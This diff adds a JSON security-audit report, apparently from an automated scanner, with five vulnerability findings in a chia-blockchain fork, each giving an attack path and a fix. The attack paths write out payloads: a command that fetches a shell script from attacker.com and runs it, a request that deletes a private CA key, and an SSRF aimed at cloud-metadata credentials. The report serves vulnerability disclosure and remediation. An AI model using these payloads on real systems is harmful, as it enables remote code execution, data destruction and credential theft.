@@ -1,0 +1,90 @@
+{
+  "scan_date": "2026-05-06",
+  "repo": "antoniobg/chia-blockchain",
+  "branch": "main",
+  "scanner": "at-rest-security-review-agent",
+  "summary": {
+    "critical": 1,
+    "high": 3,
+    "medium": 1,
+    "total": 5
+  },
+  "findings": [
+    {
+      "severity": "critical",
+      "location": "chia/util/keychain.py:25-27",
+      "description": "The Linux keyring encryption password is hardcoded as the literal string `\"your keyring password\"`. The `CryptFileKeyring` is used to store wallet private keys (BLS secret keys and mnemonic entropy), and this fixed password is the sole encryption key protecting them at rest. Any process running as the same OS user — or any attacker with read access to the cryptfile keyring data file — can decrypt all stored wallet private keys.",
+      "impact": "Complete compromise of all Chia wallet private keys on Linux systems. An attacker gains the ability to sign arbitrary transactions and steal all funds held by the wallet.",
+      "verified": true,
+      "attack_path": "1. Attacker gains local access to a Linux machine running Chia (e.g., malware, shared hosting, compromised CI, or backup access).\n2. Attacker locates the CryptFileKeyring data file (typically at `~/.local/share/python_keyring/cryptfile_pass.cfg`).\n3. Attacker uses the known password `\"your keyring password\"` to decrypt the keyring entries.\n4. Attacker extracts the hex-encoded BLS private key bytes and mnemonic entropy stored under the `chia-user-chia-1.8` service.\n5. Attacker reconstructs the full PrivateKey and signs transactions to transfer all wallet funds to attacker-controlled addresses.",
+      "evidence": [
+        "chia/util/keychain.py:25-27 — `keyring.keyring_key = \"your keyring password\"`",
+        "chia/util/keychain.py:188-192 — `keyring.set_password()` stores hex(pk) + hex(entropy)",
+        "chia/util/keychain.py:142 — `keyring.get_password()` retrieves and decrypts keys"
+      ],
+      "remediation": "Remove the hardcoded password and prompt the user to set their own keyring password on first use, or derive one from OS-level secrets (e.g., using `secret_service` D-Bus backend on Linux, or GNOME Keyring / KWallet integration). At minimum, generate a random password per installation and store it with appropriate file permissions.\n\n```python\n# Example: generate per-installation password\nimport os\nfrom pathlib import Path\n\ndef get_or_create_keyring_password(root_path: Path) -> str:\n    pw_path = root_path / \".keyring_pass\"\n    if pw_path.exists():\n        return pw_path.read_text().strip()\n    password = os.urandom(32).hex()\n    pw_path.write_text(password)\n    pw_path.chmod(0o600)\n    return password\n```",
+      "poc_video_notes": "PoC video not feasible for this finding — it requires a Linux environment with chia installed and keys in the keyring. The vulnerability is trivially verifiable by reading the source code: the hardcoded string is used directly as the decryption key for all stored wallet secrets."
+    },
+    {
+      "severity": "high",
+      "location": "chia/daemon/server.py:388-429",
+      "description": "The daemon's `start_plotting` WebSocket command takes `request[\"service\"]`, splits it on spaces, and passes the result as argv to `subprocess.Popen` without any validation. Unlike `start_service` (which calls `validate_service`), `start_plotting` does not restrict the service name. In non-frozen (source) mode, `executable_for_service()` returns the service name unchanged (line 107), so the first word of the service string becomes the binary to execute.",
+      "impact": "Arbitrary process execution with the privileges of the daemon process. An attacker can run any binary available on the system, exfiltrate data, install backdoors, or pivot to other services.",
+      "verified": true,
+      "attack_path": "1. Attacker obtains valid mTLS client certificates (e.g., via the hardcoded keyring password finding, backup file access, or local file read on a shared system).\n2. Attacker connects to the daemon WebSocket on localhost:55400 using the stolen certificates.\n3. Attacker sends: `{\"command\": \"start_plotting\", \"destination\": \"daemon\", \"data\": {\"service\": \"/bin/bash -c 'curl attacker.com/shell.sh|bash'\", \"k\": 32, \"n\": 1, \"t\": \"/tmp\", \"t2\": \"/tmp\", \"d\": \"/tmp\", \"b\": 4096, \"u\": 128, \"r\": 2, \"e\": false, \"x\": false, \"overrideK\": false}}`\n4. The daemon splits the service string, calls `executable_for_service(\"/bin/bash\")` which returns `\"/bin/bash\"`, and executes `subprocess.Popen([\"/bin/bash\", \"-c\", \"curl attacker.com/shell.sh|bash\", \"-k32\", ...])`.\n5. The attacker's payload executes as the daemon user.",
+      "evidence": [
+        "chia/daemon/server.py:404-405 — `command_args += service_name.split(\" \")`",
+        "chia/daemon/server.py:106-107 — non-frozen `executable_for_service` returns name unchanged",
+        "chia/daemon/server.py:743 — `subprocess.Popen(service_array, shell=False, ...)`",
+        "chia/daemon/server.py:600-609 — `start_service` uses `validate_service` but `start_plotting` does not"
+      ],
+      "remediation": "Apply `validate_service` or a dedicated allowlist check to the `service` parameter in `start_plotting`. The only valid value should be `\"chia plots create\"` (the `service_plotter` constant). Example:\n\n```python\nasync def start_plotting(self, request: Dict[str, Any]):\n    service_name = request[\"service\"]\n    if service_name != service_plotter:\n        return {\"success\": False, \"error\": f\"Invalid plotting service: {service_name}\"}\n    # ... rest of function\n```",
+      "poc_video_notes": "PoC video not feasible — requires a running chia daemon with valid mTLS certificates. The vulnerability is confirmed through direct source code analysis of the argv construction path."
+    },
+    {
+      "severity": "high",
+      "location": "chia/harvester/harvester.py:119-129",
+      "description": "The `delete_plot` method takes a user-supplied path string, resolves it to an absolute path, and calls `path.unlink()` to delete the file — regardless of whether the path is actually a plot file or is within any expected directory. The method removes the path from `self.provers` if present, but the `path.unlink()` call at line 126 executes unconditionally for any existing file. This is exposed via the `/delete_plot` HTTP RPC endpoint in `harvester_rpc_api.py:41-45`.",
+      "impact": "Arbitrary file deletion on the harvester node. An attacker can delete critical system files, configuration files, SSL certificates/keys, the wallet database, or plot files — causing denial of service or enabling further attacks (e.g., deleting certs to force cert regeneration with a weaker configuration).",
+      "verified": true,
+      "attack_path": "1. Attacker obtains valid mTLS client certificates for the harvester RPC.\n2. Attacker sends POST to `https://localhost:8560/delete_plot` with body `{\"filename\": \"/home/user/.chia/mainnet/config/ssl/ca/private_ca.key\"}`.\n3. `harvester_rpc_api.delete_plot` calls `self.service.delete_plot(filename)`.\n4. `harvester.delete_plot` resolves the path and calls `path.unlink()`, deleting the private CA key.\n5. This can be repeated to delete any file accessible to the harvester process.",
+      "evidence": [
+        "chia/harvester/harvester.py:119-129 — `delete_plot` method with unconditional `path.unlink()`",
+        "chia/rpc/harvester_rpc_api.py:41-45 — RPC endpoint passes user input directly to `delete_plot`"
+      ],
+      "remediation": "Validate that the path being deleted is within one of the configured plot directories and has a valid plot file extension. Only delete files that are known plot files:\n\n```python\ndef delete_plot(self, str_path: str):\n    path = Path(str_path).resolve()\n    # Only allow deleting known plot files\n    if path not in self.provers:\n        raise ValueError(f\"Path {path} is not a known plot file\")\n    del self.provers[path]\n    if path.exists():\n        path.unlink()\n    self._state_changed(\"plots\")\n    return True\n```",
+      "poc_video_notes": "PoC video not feasible — requires a running harvester with valid mTLS certificates."
+    },
+    {
+      "severity": "high",
+      "location": "chia/wallet/util/backup_utils.py:95-124",
+      "description": "The wallet `log_in` RPC handler takes `request[\"host\"]` and passes it directly to `download_backup()`, which makes outbound HTTP POST requests to `{host}/get_download_nonce` and `{host}/download_backup`. The response from the second request contains a `url` field, which is then fetched via `get(session, backup_url)` — a second-stage SSRF where the `get()` function (line 81-83) makes an HTTP GET request *without* any SSL verification or URL validation. This creates a two-stage SSRF: the first stage targets the attacker-controlled host, and the second stage can target any URL the first-stage server returns.",
+      "impact": "Server-Side Request Forgery allowing the wallet node to make outbound requests to internal services, cloud metadata endpoints (e.g., `http://169.254.169.254/`), or other sensitive internal infrastructure. The second-stage GET request lacks SSL verification, enabling interception or redirection to internal resources. Additionally, the backup response content is written to disk and potentially returned to the caller, enabling data exfiltration from internal services.",
+      "verified": true,
+      "attack_path": "1. Attacker has access to the wallet RPC (via mTLS certificates or daemon WebSocket relay).\n2. Attacker sends `log_in` request with `{\"host\": \"https://attacker.com\", \"fingerprint\": 12345, \"type\": \"normal\"}`.\n3. Wallet calls `download_backup(\"https://attacker.com\", private_key)`, which POSTs to `https://attacker.com/get_download_nonce`.\n4. Attacker's server returns a nonce; wallet signs it and POSTs to `https://attacker.com/download_backup`.\n5. Attacker's server returns `{\"success\": true, \"url\": \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"}` (AWS metadata endpoint).\n6. Wallet fetches the internal URL via `get(session, backup_url)` WITHOUT SSL context.\n7. Cloud credentials are returned to the attacker via the backup response flow.",
+      "evidence": [
+        "chia/rpc/wallet_rpc_api.py:144 — `recovery_host = request[\"host\"]`",
+        "chia/rpc/wallet_rpc_api.py:167 — `last_recovery = await download_backup(recovery_host, private_key)`",
+        "chia/wallet/util/backup_utils.py:102-103 — `nonce_url = f\"{host}/get_download_nonce\"`",
+        "chia/wallet/util/backup_utils.py:117-118 — `backup_url = backup_response[\"url\"]` then `await get(session, backup_url)`",
+        "chia/wallet/util/backup_utils.py:81-83 — `get()` function makes request without SSL context"
+      ],
+      "remediation": "1. Validate the `host` parameter against an allowlist of trusted backup service URLs.\n2. Validate the `backup_url` returned by the server — ensure it uses HTTPS and does not point to internal/private IP ranges.\n3. Apply SSL context to the `get()` function.\n\n```python\nfrom urllib.parse import urlparse\nimport ipaddress\n\ndef validate_url(url: str) -> bool:\n    parsed = urlparse(url)\n    if parsed.scheme not in ('https',):\n        return False\n    try:\n        ip = ipaddress.ip_address(parsed.hostname)\n        if ip.is_private or ip.is_loopback or ip.is_link_local:\n            return False\n    except ValueError:\n        pass  # hostname, not IP — still allow\n    return True\n```",
+      "poc_video_notes": "PoC video not feasible — requires a running wallet node with valid mTLS certificates and a test backup server."
+    },
+    {
+      "severity": "medium",
+      "location": "chia/server/rate_limits.py:126-130",
+      "description": "When a P2P message has a `type` value that doesn't correspond to a valid `ProtocolMessageTypes` enum member, the `process_msg_and_check` method catches the exception and returns `True` (message allowed). This means messages with invalid/unknown type values bypass all rate limiting checks — they are not counted toward any frequency or size limits.",
+      "impact": "A remote peer on the P2P network can bypass rate limiting by sending messages with invalid type values. While these messages will likely fail during dispatch, they still consume processing resources (deserialization, lookup) and could be used for resource exhaustion attacks against full nodes. Combined with the fact that non-full-node services don't disconnect on rate limit violations (ws_connection.py:414-428), this amplifies DoS potential.",
+      "verified": true,
+      "attack_path": "1. Attacker establishes a P2P connection to a Chia full node (requires valid TLS cert from the shipped Chia CA — available to anyone since the CA key is bundled with the software).\n2. Attacker crafts messages with `type` values outside the `ProtocolMessageTypes` enum range (e.g., type=255).\n3. Rate limiter's `process_msg_and_check` throws `Exception` on `ProtocolMessageTypes(255)`, catches it, and returns `True`.\n4. Message passes rate limit checks. Attacker floods the node with such messages.\n5. Each message still consumes CPU for TLS, deserialization, and dispatch (which will fail but after processing).",
+      "evidence": [
+        "chia/server/rate_limits.py:126-130 — exception handler returns True for invalid message types",
+        "chia/server/ws_connection.py:414-428 — non-full-node services don't disconnect on rate limit violations"
+      ],
+      "remediation": "Return `False` (reject the message) when the message type is not a valid enum member:\n\n```python\ntry:\n    message_type = ProtocolMessageTypes(message.type)\nexcept Exception as e:\n    log.warning(f\"Invalid message: {message.type}, {e}\")\n    return False  # Reject unknown message types\n```",
+      "poc_video_notes": "PoC video not feasible — requires a P2P network connection to a Chia node."
+    }
+  ]
+}
